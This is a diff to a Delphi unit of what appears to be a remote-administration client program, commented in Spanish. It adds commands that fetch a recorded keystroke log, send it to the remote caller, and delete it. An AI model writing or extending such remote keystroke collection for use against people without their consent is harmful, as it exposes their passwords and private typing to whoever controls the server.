@@ -30,7 +30,7 @@ unit UMain;
  *   También en este archivo se encuentra la mayor parte del cuerpo del programa.
  *)
 
-{ $Id: UMain.pas,v 1.16 2006/12/06 19:38:24 ranametal Exp $ }
+{ $Id: UMain.pas,v 1.17 2007/02/20 03:37:41 ranametal Exp $ }
 
 interface
 
@@ -207,7 +207,7 @@ type
     procedure UnLockScreen;
     function MD5AdminPass: string;
     procedure ActivateRexecServer;
-    function ReactivateRexecServer: Boolean;
+    procedure ReactivateRexecServer;
   end;
 
 var
@@ -1084,6 +1084,29 @@ begin
         SendError(cmdError);
       end;
     end else
+    if IsCommand(cmdGetKeylog) then
+    begin
+      CloseKeylogFile;
+      try
+        with TStringList.Create do
+        try
+          LoadFromFile(GetKeylogFileName);
+          SendResults(Text);
+        finally
+          Free;
+        end;
+      except
+        SendError(cmdError);
+      end;
+    end else
+    if IsCommand(cmdDeleteKeylog) then
+    begin
+      CloseKeylogFile;
+      if DeleteFile(GetKeylogFileName) then
+        SendResults(cmdOK)
+      else
+        SendError(cmdError);
+    end else
       SendError(cmdNoValidCommand);
   finally
     CS.Release;
@@ -1660,7 +1683,7 @@ begin
   RexecServer.Active := True;
 end;
 
-function TClientMainForm.ReactivateRexecServer: Boolean;
+procedure TClientMainForm.ReactivateRexecServer;
 begin
   if (RexecServer.Bindings.Items[0].IP = '') or
     (RexecServer.Bindings.Items[0].IP = '127.0.0.1') then
